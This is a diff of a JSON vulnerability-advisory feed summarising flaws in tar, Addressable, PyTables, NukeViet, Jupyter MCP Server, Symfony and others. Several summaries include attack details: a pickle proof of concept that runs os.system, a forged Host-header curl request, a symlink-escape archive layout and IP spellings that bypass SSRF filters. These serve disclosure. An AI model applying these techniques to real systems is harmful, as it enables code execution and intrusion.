+      "summary": "### Summary\n\nWith default options, `tar.x()` in `tar@7.5.22` (and every release since 7.5.5) extracts a symbolic link that resolves outside the extraction directory when the link target passes through another symlink from the same archive and then uses `..` \u2014 for example `sub/up -> ..` followed by `esc -> sub/up/..`. Both symlink-target checks collapse `..` lexically before considering symlinks, so the intermediate symlink is never seen, while the kernel resolves it before applying `..`. With enough nesting the extracted link resolves to `/`.\n\nThis breaks the README guarantee that \"`Link` and `SymbolicLink` entries are not allowed to target locations outside of the extraction folder\", and gives any application that later reads or writes extracted paths file read/write outside the extraction root (the same impact model as GHSA-9ppj-qmqm-q256). It is a regression of the containment added for GHSA-8qq5-rm4j-mr97 (7.5.3\u20137.5.4 reject the chain; 7.5.5\u20137.5.22 accept it), and it also bypasses the `[SYMLINK]` check added for GHSA-83g3-92jg-28cx. A self-contained PoC, measured version matrix, and a remote-read deployment example are below.\n\n### Details\n\n### Malicious archive\n\nThree entries, no file contents needed:\n\n```\nsub/        Directory\nsub/up      SymbolicLink -> ..          lexical: \"sub/..\"    = \".\"    (inside)\nesc         SymbolicLink -> sub/up/..   lexical: \"sub/up/..\" = \"sub\"  (inside)\n```\n\nOn disk, the kernel resolves `esc` as `sub/up` \u2192 `<cwd>`, then `..` \u2192 **parent of `<cwd>`**.\n\n### Root cause 1 \u2014 lexical escape check in `[STRIPABSOLUTEPATH]`\n\n`src/unpack.ts:284-291` at v7.5.22 (`dist/commonjs/unpack.js:278-281`):\n\n```ts\n// Resolve linkpath relative to the entry's directory.\n// `path.posix` is safe to use because we're operating on\n// tar paths, not a filesystem.\nconst entryDir = path.posix.dirname(entry.path)\nconst resolved = path.posix.normalize(\n  path.posix.join(entryDir, parts.join('/')),\n)\n// If the resolved path escapes (starts with ..), reject it\nif (re",
+      "link": "https://github.com/advisories/GHSA-3wwj-8j6r-q339",
+      "published": "2026-12-02T00:54:08Z",
       "source": "GitHub Security Advisories",
       "tags": [
         "github",
@@ -288,7 +338,7 @@
         "oss"
       ],
       "cve_ids": [
-        "CVE-2026-137187"
+        "CVE-2026-140250"
       ],
       "in_kev": false,
       "kev_date_added": null,
@@ -304,11 +354,11 @@
       "stack_match": []
     },
     {
-      "id": "CVE-2026-114496",
-      "title": "codebase-memory-mcp: git option injection through base_branch in detect_changes allows writing a file outside the project",
-      "summary": "### Summary\n\nBefore 0.9.0 the `base_branch` argument of the `detect_changes` tool was checked for shell metacharacters but not for a leading dash. The value was placed in the revision position of a `git diff` invocation, so a value shaped like a git option was honoured by git. An option such as `--output=<path>` made git write its diff to a caller-chosen file.\n\n### Impact\n\nA caller of detect_changes can create or overwrite a file with Git diff output at a caller-chosen path, subject to the server process's permissions. This is the demonstrated integrity impact; arbitrary code execution was not demonstrated.\n\n### Patches\n\nFixed in stable 0.9.0. Option-like values are rejected before Git is invoked. In the verified v0.12.1 release, both since and its base_branch alias pass through the leading-dash check, and the regression verifies rejection.\n\n### Workarounds\n\nUpgrade to a fixed release. codebase-memory-mcp recommends v0.12.1, which was verified to contain this fix.\n\n### Credit\n\nReported privately by Aaron (@aaronjmars). codebase-memory-mcp thanks them for the report and re-verification.",
-      "link": "https://github.com/advisories/GHSA-2vj2-hwgx-6f23",
-      "published": "2026-12-01T00:41:55Z",
+      "id": "CVE-2026-141535",
+      "title": "Addressable URI#hostname strips brackets from hosts that aren't IP literals",
+      "summary": "### Impact\n\n`Addressable::URI.parse` accepts a host in brackets even when the text inside isn't an IPv6 address or an IPvFuture literal, such as `http://[127.0.0.1]/` or `http://[localhost]/`. `#host` keeps the brackets, but `#hostname` strips them, so code that checks `host` and connects to `hostname` checks one name and connects to another. `Net::HTTP` connects to `hostname` when given an Addressable URI.\n\nRFC 3986 \u00a73.2.2 allows brackets only around an IP-literal: an IPv6 address or an IPvFuture literal (`v1.\u2026`). Ruby's `URI` and curl reject anything else. The bracketed form of a name or IPv4 address doesn't resolve: `IPAddr.new(\"[127.0.0.1]\")` raises and `Resolv.getaddresses(\"[127.0.0.1]\")` returns `[]`, while the stripped form resolves normally. A valid IPv6 literal such as `[::1]` isn't affected, because `IPAddr` accepts its bracketed form.\n\nAn application is affected if it:\n\n- parses an untrusted URL with Addressable,\n- checks the destination using `#host`, and permits a host through even if it doesn't resolve, and\n- connects using `#hostname`, for example by passing the Addressable URI to `Net::HTTP`.\n\nThe request then reaches loopback or another internal address that the check would otherwise have blocked. A check that treats names that don't resolve as blocked isn't affected.\n\n### Affected Versions\n\nThis vulnerability affects Addressable >= 2.3.5, where `#hostname` began stripping the brackets from any bracketed host. In earlier versions, `#hostname` doesn't exist or returns the host unchanged. It is fixed in 2.10.0, where `URI.parse`, `URI.new` and the host setters raise `InvalidURIError` for brackets in a host that don't enclose an IPv6 address or an IPvFuture literal, as Ruby's `URI` does.\n\n### Workarounds\n\n- Check the same value used to connect: generally prefer `hostname` over `host` for SSRF checks, avoid checking `host` but then connecting to `hostname`, only connect to the same address that an SSRF check was performed on.\n- Reject a URI whose `host`",
+      "link": "https://github.com/advisories/GHSA-c7j3-jq7p-v3pr",
+      "published": "2026-12-01T23:55:10Z",
       "source": "GitHub Security Advisories",
       "tags": [
         "github",
@@ -316,7 +366,7 @@
         "oss"
       ],
       "cve_ids": [
-        "CVE-2026-114496"
+        "CVE-2026-141535"
       ],
       "in_kev": false,
       "kev_date_added": null,
@@ -327,16 +377,16 @@
       "is_zero_day": false,
       "is_high_severity": true,
       "is_priority_product": false,
-      "epss": 0.00194,
-      "epss_percentile": 0.05197,
+      "epss": null,
+      "epss_percentile": null,
       "stack_match": []
     },
     {
-      "id": "CVE-2026-114495",
-      "title": "codebase-memory-mcp: Heap buffer overflow on artifact import via int-truncated decompression capacity",
-      "summary": "### Summary\n\nWhen a repository contains a `.codebase-memory/` artifact, indexing it imports the artifact automatically. Before 0.9.0 the decompression buffer was allocated with the 64-bit `original_size` from the attacker-controlled `artifact.json`, but the capacity handed to the Zstandard decompressor was truncated to `int`. A size with bit 31 set became negative, was sign-extended back to a huge `size_t`, and the decompressor wrote the frame's full content past the real allocation.\n\n### Impact\n\nIndexing a malicious repository could corrupt heap memory with attacker-controlled bytes: a reliable crash and potentially code execution. No extra interaction beyond indexing the repository is needed.\n\n### Patches\n\nFixed in stable 0.9.0. The import path takes the decompressed size from the Zstandard frame header, validates it against the metadata and a size cap, and uses the same size_t capacity for allocation and decompression. The decoded length is checked. codebase-memory-mcp has verified this correction in published v0.12.1, together with the size-mismatch regression. That regression is not a direct multi-gigabyte reproduction; this advisory does not claim that all decompression resource-exhaustion cases are eliminated.\n\n### Workarounds\n\nUpgrade to a fixed release; the codebase-memory-mcp verified recommendation is v0.12.1. On affected versions, avoid indexing untrusted repositories that contain a .codebase-memory/ artifact.\n\n### Credit\n\nReported privately by Aaron (@aaronjmars). codebase-memory-mcp thanks them for the precise report and re-verification.",
-      "link": "https://github.com/advisories/GHSA-8xwq-xv2x-853r",
-      "published": "2026-12-01T00:39:56Z",
+      "id": "CVE-2026-141524",
+      "title": "Addressable::Template#match and #extract take variable names from the URI, so a URI can add or reassign variables",
+      "summary": "### Impact\n\n`Addressable::Template#match` and `#extract` take the name of a variable in a `;`, `?` or `&` expression from the URI, not from the template, when the variable isn't exploded. The template `/search{?q}` matches `/search?admin=true` and gives `{\"q\" => nil, \"admin\" => \"true\"}`: the mapping has a variable the template doesn't have, and `q` is missing its value. The URI can also give its value to another of the template's variables, which takes the first value it's given. `/files{;version}/{id}` matches `/files;id=secret/42` and gives `id` the value `\"secret\"`, not the `42` in its place in the path.\n\nA URI Template can only expand such a variable to its own name followed by `=` (Sections 3.2.7 to 3.2.9 of RFC 6570), and matching assigns the parts of a URI \"to the named variables\" (Section 1.4). So these URIs aren't expansions of the template, and the mappings name variables that the URI's text doesn't give them.\n\nAn application is affected if it matches an untrusted URI against a template with an unexploded `;`, `?` or `&` expression, and does one of these:\n\n- uses the mapping's names as a list of the parameters it accepts, for example by passing the whole mapping on to set attributes or to build a database query;\n- trusts that a variable's value comes from where the template puts it, as with a `;` expression before a path variable;\n- uses a processor whose `restore` acts on a value by its name, such as recording an identifier. `restore` is called with the name the URI gives, so a query parameter can make `restore` act again for a variable the template takes from the path. The processor then records the query's value, while the mapping keeps the path's;\n- relies on a processor's `match` pattern to restrict the value of such a variable. Another expression's variable can take the text and give it the restricted variable's name, so the pattern isn't applied.\n\nExploded variables, such as `{?q*}`, aren't affected: the names they take from the URI are kept inside ",
+      "link": "https://github.com/advisories/GHSA-q5vw-6v74-fg2g",
+      "published": "2026-12-01T23:36:55Z",
       "source": "GitHub Security Advisories",
       "tags": [
         "github",
@@ -344,7 +394,7 @@
         "oss"
       ],
       "cve_ids": [
-        "CVE-2026-114495"
+        "CVE-2026-141524"
       ],
       "in_kev": false,
       "kev_date_added": null,
@@ -355,78 +405,20 @@
       "is_zero_day": false,
       "is_high_severity": true,
       "is_priority_product": false,
-      "epss": 0.00196,
-      "epss_percentile": 0.05327,
+      "epss": null,
+      "epss_percentile": null,
       "stack_match": []
     },
     {
-      "id": "CVE-2026-114494",
-      "title": "codebase-memory-mcp: Stack out-of-bounds write in query_graph via a RETURN or WITH clause with more than 32 items",
-      "summary": "### Summary\n\nBefore 0.9.0 the Cypher parser did not bound the number of projection items in a `RETURN` or `WITH` clause, while the projection executors indexed fixed 32-element stack arrays with a loop bounded by the parsed count. A query with more than 32 projection items written through the `query_graph` tool wrote past those arrays. A related path read uninitialized stack slots when building result columns, even when no node matched.\n\n### Impact\n\nStack memory corruption in the server process from a single tool argument: a reliable crash, and potentially worse depending on layout. Reachable by any caller of `query_graph`, including an agent whose queries are influenced by untrusted content.\n\n### Patches\n\nFixed in stable 0.9.0. Projection counts are checked before execution. In the verified v0.12.1 release, RETURN is bounded to 32 items and WITH to 16 items; oversized clauses are rejected rather than silently truncated. Both projection-limit regressions passed in the release-source verification.\n\n### Workarounds\n\nUpgrade to a fixed release. codebase-memory-mcp recommends v0.12.1, which has been verified to contain this fix.\n\n### Credit\n\nReported privately by Aaron (@aaronjmars). codebase-memory-mcpthanks them for the thorough report and re-verification.",
-      "link": "https://github.com/advisories/GHSA-vpgh-g3jg-ggx9",
-      "published": "2026-12-01T00:37:12Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2026-114494"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": 0.00175,
-      "epss_percentile": 0.04084,
-      "stack_match": []
-    },
-    {
-      "id": "CVE-2026-134019",
-      "title": "PyTables: Remote code execution via auto-unpickled HDF5 attributes",
-      "summary": "### Summary\nPyTables stores non-primitive Python objects as pickled HDF5 attributes and, on read, auto-unpickles them using a heuristic (a `numpy.bytes_` scalar whose value ends in `b'.'` is treated as a pickle) with no allowlist and no safe unpickler. As a result, merely opening a malicious `.h5` file and reading a metadata attribute can execute attacker-controlled code. HDF5 is widely perceived as a safe, code-free data format (like `.npy` / Parquet), so consumers do not expect that reading metadata runs code.\n\n### Affected\n`tables` (PyTables) `<= 3.12`. `pandas.read_hdf()` builds on PyTables and reads node attributes, widening reach. v3.12 keeps automatic unpickling enabled by default for compatibility; see the workaround below.\n\n### Root cause (`tables/attributeset.py`)\n- `maybe_pickled` heuristic (~lines 326-330): any `np.bytes_` attribute ending in `b'.'` is assumed\n  to be a pickle.\n- `pickle.loads(value)` at ~lines 345 / 358 / 361 / 374 / 377, reached from\n  `AttributeSet.__getattr__` (~308) and `AttributeSet.__getitem__` (~592).\n\nUntil v3.12 there was no opt-out. v3.12 adds `allow_pickle=False` / `ALLOW_PICKLE = False`, but automatic unpickling remains enabled by default.\n\n### Proof of Concept (verified on `tables==3.11.1`, Python 3.12)\n\n`attacker.py` (crafts the file; executes nothing):\n\n```python\nimport sys, os, tables\n\nclass Exploit:\n    def __reduce__(self):\n        return (os.system, (\"touch \" + sys.argv[1],))\n\nf = tables.open_file(\"malicious.h5\", mode=\"w\")\nf.root._v_attrs.description = Exploit()  # pickled into an HDF5 attribute\nf.close()\n```\n\n`victim.py` (stock PyTables; opens the untrusted file and reads one attribute):\n\n```python\nimport tables\n\nf = tables.open_file(\"malicious.h5\", mode=\"r\")\ndesc = f.root._v_attrs.description  # triggers pickle.loads()\nf.close()\n```\n\nRun:\n\n```bash\npython3 attacker.py \"$PWD/SENTINEL\"   # no SENTINEL yet\npython3 victim.py                     # SENTINEL created => code execution\n```\n\nObserved: after crafting, no sentin",
-      "link": "https://github.com/advisories/GHSA-3r7g-mq96-7hhc",
-      "published": "2026-11-30T21:47:58Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2026-134019"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": 0.00851,
-      "epss_percentile": 0.55722,
-      "stack_match": [
-        "python"
-      ]
-    },
-    {
-      "id": "https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-nov2026-java-rce-eCa6ss9z?vs_f=Cisco%20Security%20Advisory%26vs_cat=Security%20Intelligence%26vs_type=RSS%26vs_p=Vulnerability%20in%20Oracle%20OpenJDK%20(Java4Shell)%20Affecting%20Cisco%20Products:%20November%202026%26vs_k=1",
-      "title": "Vulnerability in Oracle OpenJDK (Java4Shell) Affecting Cisco Products: November 2026",
-      "summary": "On November 17, 2026, Oracle announced the availability of fixes for a vulnerability in OpenJDK that could lead to remote code execution identified by CVE-2026-114938. The vulnerability affects OpenJDK Java 17.0.6 and later on x86-64 platforms when processing Base64 encoded content. For more information, see the Oracle Critical Security Patch Update Advisory - November 2026 and the OpenJDK Vulnerability Advisory: 2026/11/17 . For additional information, see the Talos blog post: Talos Threat Advisory CVE-2026-114938: Critical vulnerability in OpenJDK JAVA This advisory will be updated as additional information becomes available. This advisory is available at the following link: https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-nov2026-java-rce-eCa6ss9z Security Impact Rating: High CVE: CVE-2026-114938",
-      "link": "https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-nov2026-java-rce-eCa6ss9z?vs_f=Cisco%20Security%20Advisory%26vs_cat=Security%20Intelligence%26vs_type=RSS%26vs_p=Vulnerability%20in%20Oracle%20OpenJDK%20(Java4Shell)%20Affecting%20Cisco%20Products:%20November%202026%26vs_k=1",
-      "published": "2026-11-30T21:31:10+00:00",
-      "source": "Cisco Security Advisories (PSIRT)",
+      "id": "https://security.paloaltonetworks.com/CVE-2026-114938",
+      "title": "CVE-2026-114938 Portfolio Status: Impact of Java Vulnerability (CVE-2026-114938) on Palo Alto Networks Products (Severity: CRITICAL)",
+      "summary": "",
+      "link": "https://security.paloaltonetworks.com/CVE-2026-114938",
+      "published": "2026-12-01T22:30:00+00:00",
+      "source": "Palo Alto Security Advisories",
       "tags": [
         "network",
-        "cisco",
+        "paloalto",
         "psirt",
         "advisory"
       ],
@@ -443,15 +435,15 @@
       "is_high_severity": true,
       "is_priority_product": false,
       "epss": 0.72539,
-      "epss_percentile": 0.99602,
+      "epss_percentile": 0.99448,
       "stack_match": []
     },
     {
-      "id": "CVE-2026-94597",
-      "title": "NukeViet CMS: Remote Code Execution via image-upload bypass chain (PHP short-tag detection bypass + double-extension filename)",
-      "summary": "### Impact\n\nThis is a Remote Code Execution (RCE) vulnerability (`CWE-434`) reachable through NukeViet's file-upload pipeline (`NukeViet\\Files\\Upload::save_file()`).\nThe pipeline is used by the admin uploader and by user-facing endpoints: avatar, banner, and comment attachments (when enabled).\n\nAn attacker uploads a valid image (for example a GIF) with PHP code appended after the image data - a polyglot - and passes every upload check by chaining four weaknesses:\n\n1. `verify_image()` scanned only for the `<?php` and `<?=` tags and missed the `<?` short-open tag (`CWE-184`).\n2. The filename sanitizer preserved dots, so `shell.php.jpg` kept its embedded `.php`.\n3. Extension validation inspected only the last extension.\n4. The generated `.htaccess` rule blocked `.php` only at the end of the URI, so `shell.php.jpg` was not blocked (`CWE-184`).\n\nOn servers configured with `short_open_tag = On` and Apache `mod_php` using `AddHandler application/x-httpd-php .php`, the uploaded file is executed as PHP.\nThis yields arbitrary OS command execution as the web-server user (for example `www-data`): full site compromise, disclosure of database credentials, arbitrary file read/write, and pivoting into the internal network or the cloud metadata service.\n\nWho is impacted:\n\n- Any NukeViet 4.6.x site running that Apache/mod_php configuration is exposed to full RCE.\n- Sites on PHP-FPM, `SetHandler` / `FilesMatch \\.php$`, nginx, or OpenLiteSpeed are not exposed to the execution step, but the upload-validation defects still apply as defense-in-depth issues.\n\n### Patches\n\nYes. The issue is fixed in the next release (commit `570307107`).\nThe fix hardens the upload pipeline at the application layer, so protection no longer depends on the web-server configuration:\n\n- `verify_image()` now also detects the `<?` short-open tag. It normalizes the matched snippet to `<?php ` before tokenizing, so detection is independent of the scanning server's `short_open_tag` setting and the polyglot is rejecte",
-      "link": "https://github.com/advisories/GHSA-2cvj-x8hg-6wcq",
-      "published": "2026-11-30T21:05:01Z",
+      "id": "CVE-2026-141530",
+      "title": "Addressable pure IDNA implementation skips the nameprep bidi rule, so hosts under different domains can display identically",
+      "summary": "### Impact\n\nNameprep, part of IDNA2003, requires a label with a right-to-left character to have no left-to-right characters, and to start and end with a right-to-left character (Section 6 of RFC 3491 and Section 6 of RFC 3454). Without the rule, two strings with the same characters in a different order can display identically. `Addressable::IDNA.to_unicode` in the pure-Ruby IDNA implementation, and so `Addressable::URI#display_uri`, doesn't apply the rule, so it decodes labels that break it. The native implementation, which uses libidn, applies the rule and isn't affected.\n\nWhen a label is next to a right-to-left label, the bidirectional algorithm can display its digits or letters on the other side of the dot between them. A label that breaks the rule lets an attacker choose which side they end up on, so a host under a domain the attacker controls can display identically to a host under a different domain. `xn--1-3mcxl0f.23.example`, under `23.example`, is displayed as `1\u0634\u0631\u0643\u0629.23.example`, which in a left-to-right context renders the same as `\u0634\u0631\u0643\u0629.123.example`, a host under `123.example`.\n\nThe practical risk is limited. The _target_ host has to have a right-to-left label with digits next to the dot on either side of it, such as `123` in `\u0634\u0631\u0643\u0629.123.example`, and the attacker needs a domain whose name completes the target's, such as `23.example` for a host under `123.example`. A user has to trust the displayed host. The rule applies to each label separately, so even with it, two hosts made of valid labels can display identically, such as `\u0627\u0628.1.example` and `1.\u0627\u0628.example`.\n\n### Affected Versions\n\nThis vulnerability affects Addressable >= 2.0.0 when the pure-Ruby IDNA implementation is in use, which is when the `idn-ruby` gem isn't installed. It is fixed in 2.10.0, where the pure-Ruby `to_unicode` returns a label that breaks the rule unchanged, as libidn does.\n\n### Workarounds\n\n- Install libidn and the `idn-ruby` gem, so that Addressable uses the native IDNA implementatio",
+      "link": "https://github.com/advisories/GHSA-fccw-gx6q-mh6c",
+      "published": "2026-12-01T21:44:23Z",
       "source": "GitHub Security Advisories",
       "tags": [
         "github",
@@ -459,93 +451,7 @@
         "oss"
       ],
       "cve_ids": [
-        "CVE-2026-94597"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": 0.00784,
-      "epss_percentile": 0.52599,
-      "stack_match": [
-        "nginx"
-      ]
-    },
-    {
-      "id": "CVE-2026-134024",
-      "title": "TastyIgniter: Unrestricted outbound URL fetch in Media::addFromUrl() is a latent SSRF gadget",
-      "summary": "### Summary\nThe framework-level media-attachment helper `Media::addFromUrl()` performs an outbound HTTP GET against a caller-supplied URL with no host/scheme validation \u2014 no protection against loopback, link-local/cloud-metadata, or private-network targets. No shipped feature in the current codebase currently calls this method, so there is no live attack path today, but any future first-party or marketplace-extension feature (e.g. \"import image from URL\") that naturally reaches for this existing public method would inherit an unprotected SSRF primitive.\n\n### Details\n`src/Flame/Database/Attach/Media.php` (lines 157-175):\n\n    public function addFromUrl(string $url, $filename = null, ?string $tag = null): self\n    {\n        $response = Http::get($url);\n        ...\n    }\n\nA full grep of `tastyigniter/core` and all currently bundled first-party extensions found no caller of this method anywhere \u2014 it is currently unreachable/dead code.\n\n### PoC\nExecuted via `php artisan tinker` against a safe, owned local target (the application's own `/robots.txt`) to demonstrate the underlying mechanism fires without any validation:\n\n    Http::get($url) // called with a loopback URL\n    -> successful: true, status: 200, body returned unmodified\n\nThe call to `Http::get()` inside `addFromUrl()` executes unconditionally before any other logic runs; no host allowlist, scheme restriction, or private-IP block is present.\n\n### Impact\nNo impact today, since nothing in the current codebase calls this method. If a future feature (first-party or third-party marketplace extension) wires an admin- or user-facing \"fetch image from URL\" capability to this existing method, whoever can reach that feature would be able to make the server issue requests to internal-network services or cloud metadata endpoints that should never be reachable externally. Reporting proactively so it can be hardened at the source before any caller is added.",
-      "link": "https://github.com/advisories/GHSA-rfq9-vxwf-vmg8",
-      "published": "2026-11-30T20:57:01Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2026-134024"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": 0.00459,
-      "epss_percentile": 0.31784,
-      "stack_match": []
-    },
-    {
-      "id": "CVE-2026-134022",
-      "title": "TastyIgniter: Password-reset request endpoint leaks account existence via response-time side channel",
-      "summary": "### Summary\nWhile the \"forgot password\" endpoint returns an identical response body regardless of whether an account exists, it performs measurably more work (a database write plus sending an email) on the \"account exists\" path than on the \"no such account\" path, allowing account enumeration via response timing under a real mail configuration.\n\n### Details\n`onRequestResetPassword()` (`src/Http/Controllers/Login.php`, ~lines 164-183) only calls `resetPassword()` and `mailSendResetPasswordRequest()` inside the branch where a matching user is found. The shipped `.env.example` defaults to `QUEUE_CONNECTION=sync`, meaning \"queued\" mail is actually sent inline within the request in a typical out-of-the-box deployment \u2014 with a real SMTP backend, the connect+send round-trip (commonly 100ms-2s) creates a measurable timing difference versus the \"no such account\" path, which does no such work.\n\n### PoC\nMeasured locally with `MAIL_MAILER=log` (fast local file write): no measurable timing difference was observed in this configuration, as expected, since `log` does not represent a real SMTP round-trip. The finding is a confirmed mechanism in source but is environment-dependent; it would be expected to be measurable against a production deployment using a real SMTP backend, which was not available to test directly in this review.\n\n### Impact\nLets an attacker build a list of valid staff/customer email addresses by timing repeated password-reset requests against a production deployment with real SMTP \u2014 useful for follow-on phishing or credential-stuffing campaigns, not a break-in by itself.",
-      "link": "https://github.com/advisories/GHSA-w5x6-r6v9-m8mg",
-      "published": "2026-11-30T20:50:44Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2026-134022"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": 0.00367,
-      "epss_percentile": 0.22673,
-      "stack_match": []
-    },
-    {
-      "id": "CVE-2026-137189",
-      "title": "Jupyter MCP Server: Host-header spoof bypasses the CVE-2026-77359/GHSA-9x8x-crjq-g64h fix",
-      "summary": "## Summary\n\nThe fix for CVE-2026-77359/CVE-2026-77318 (GHSA-9x8x-crjq-g64h) added a middleware that checks whether `request.url.hostname` is `localhost`/`127.0.0.1`/`::1` before allowing access to the `/api/connect`, `/api/stop`, and `/api/healthz` management routes. That check reads Starlette's parsed URL, which is built from the client-supplied `Host` header whenever one is present - not from the actual TCP peer address. A single request with a forged `Host: localhost` header, regardless of where it actually originates, passes the check.\n\n## Details\n\n- `jupyter_mcp_server/server.py:105-169` - `ManagementRouteSecurityMiddleware.dispatch` and `_is_local_hostname` (lines 110-111) do a pure string comparison against the parsed Host header, never referencing `request.client` or `scope[\"client\"]` (confirmed via grep - neither appears anywhere in this file).\n- Confirmed against the actual pinned dependency: `starlette==1.6.0`'s `datastructures.py` builds `URL.netloc` from `scope[\"headers\"]`'s host entry (validated only against a syntax regex) whenever present, falling back to `scope[\"server\"]` (the real bind address) only if the header is absent or malformed.\n- `utils.py:429` - the server still binds `0.0.0.0` by default, so this is reachable from the network, not just localhost.\n\n## Proof of Concept\n\nStarted the real server (`--insecure-mcp-noauth --transport streamable-http`).\n\n`curl -X PUT /api/connect -H \"Host: evil.com\"` correctly returns 421 Misdirected Request.\n\nThe same request with `-H \"Host: localhost\"` and a full attacker-controlled payload (`code_sandbox_url`, `document_url`, tokens) is accepted - server logs confirm the `connect()` handler ran, `DocumentCodeSandbox(**data)` validated, and `set_config()` overwrote the live server's `code_sandbox_url` with the attacker's URL, followed by the server actually attempting to connect a kernel to attacker infrastructure.\n\n## Scoping\n\nIn `--mcp-token` (secure) mode, `/api/connect` and `/api/stop` still correctly requ",
-      "link": "https://github.com/advisories/GHSA-f8rf-rcrx-h6r9",
-      "published": "2026-11-30T20:39:44Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2026-137189"
+        "CVE-2026-141530"
       ],
       "in_kev": false,
       "kev_date_added": null,
@@ -561,11 +467,11 @@
       "stack_match": []
     },
     {
-      "id": "CVE-2026-94562",
-      "title": "NukeViet CMS: Remote Code Execution via unrestricted custom field validation callback in the `users` module",
-      "summary": "### Impact\n\n_What kind of vulnerability is it? Who is impacted?_\n\nThe `users` module lets an administrator define custom profile fields. When a field uses the `callback` validation type, the supplied function name (`func_callback`) was accepted after only a `function_exists()` check \u2014 with **no allow-list and no restriction on which functions may be used**.\n\nAs a result, a function such as `system`, `exec`, `shell_exec` or `passthru` could be stored as the field's validator. The value is later passed to `call_user_func($func_callback, $value)` in `modules/users/fields.check.php` when the field is submitted (e.g. via `editinfo`, `register`, or admin edit), causing **arbitrary command execution on the server** under the web-server account (e.g. `www-data`).\n\n**Type:** Unsafe reflection / code injection leading to OS command execution (RCE).\n\n**Who is impacted / preconditions:**\n\n- Creating a malicious callback field requires the **users module field-management privilege, which is gated behind super-administrator access (`NV_IS_SPADMIN`)** \u2014 it is *not* reachable by a low-privilege admin or a normal user.\n- Once such a field exists, the callback runs whenever the field is validated (including by unprivileged users), but the trust boundary that is crossed is **super-admin \u2192 OS command execution as the web user**, not root and not an anonymous-to-admin escalation.\n\nBecause exploitation requires an already highly-trusted super-administrator and execution is confined to the unprivileged web account, the real-world severity is **Medium**, not critical.\n\n- **CVSS 3.1:** `AV:N/AC:L/PR:H/UI:N/S:U/C:H/I:H/A:H` = **7.2 (High)**\n\n### Patches\n\n_Has the problem been patched? What versions should users upgrade to?_\n\nYes. Validation of `func_callback` is now enforced against an explicit allow-list at write time. A callback function is only stored when it both exists **and** is declared in a new site configuration whitelist:\n\n```php\n// config.php\n$global_config['user_field_callbacks']",
-      "link": "https://github.com/advisories/GHSA-hjxg-4v29-j33c",
-      "published": "2026-11-30T20:32:58Z",
+      "id": "CVE-2026-123125",
+      "title": "Symfony: Ip Constraint public/private Modes Accept IPv4-Mapped and IPv4-Compatible IPv6 Addresses: SSRF Filter Bypass",
+      "summary": "### Description\n\n`Symfony\\Component\\Validator\\Constraints\\IpValidator` decides the public, private and reserved classification for the `Ip` constraint's filtered modes solely from PHP's `FILTER_FLAG_NO_PRIV_RANGE` and `FILTER_FLAG_NO_RES_RANGE` flags, with no second check.\n\nThose flags are an incomplete basis for this purpose, in two ways.\n\n**Whole ranges are covered by neither flag.** `100.64.0.0/10` (RFC 6598 shared address space, which is genuinely routed internal space), the TEST-NET ranges `192.0.2.0/24`, `198.51.100.0/24`, `203.0.113.0/24`, and `198.18.0.0/15` (RFC 2544 benchmarking) are accepted by every mode, as is the entire IPv6 special-purpose family: 6to4 (`2002::/16`), Teredo (`2001::/32`), NAT64 (`64:ff9b::/96`, `64:ff9b:1::/48`), documentation (`2001:db8::/32`) and benchmarking (`2001:0002::/48`).\n\n**Classification is also spelling dependent for IPv6.** `::7f00:1` is accepted by every mode, while `::127.0.0.1`, the same 128 bits, is rejected by `NO_RES` from PHP 8.3 onward. PHP 8.3 added a reserved-range rule for `::ffff:0:0/96`, so `::ffff:127.0.0.1` is accepted on PHP 8.1 and 8.2 but rejected from 8.3, while the `::7f00:1` spelling and the `NO_PRIV` mode remain bypassed on every version up to 8.5.\n\nA developer using `#[Assert\\Ip(version: Ip::ALL_ONLY_PUBLIC)]` or `Ip::ALL_NO_PRIV` as an anti-internal-address guard is therefore bypassed. The strongest cases are IPv4-mapped addresses in `ALL_NO_PRIV` mode, and carrier-grade NAT space in the public-only modes. A mapped address connects to the RFC 1918 or loopback host it embeds. On PHP 8.3 and later, `ALL_ONLY_PUBLIC` rejects IPv4-mapped addresses. The IPv4-compatible spelling `::7f00:1` is misclassified on every version, but it does not connect to loopback on Linux:\n\n```php\n$validator->validate('::ffff:10.0.0.1', new Ip(version: Ip::ALL_NO_PRIV));  // 0 violations\n$validator->validate('2002:7f00:1::', new Ip(version: Ip::ALL_ONLY_PUBLIC));   // 0 violations\n$validator->validate('100.64.0.1', new Ip(ve",
+      "link": "https://github.com/advisories/GHSA-4qpf-57w4-m3wc",
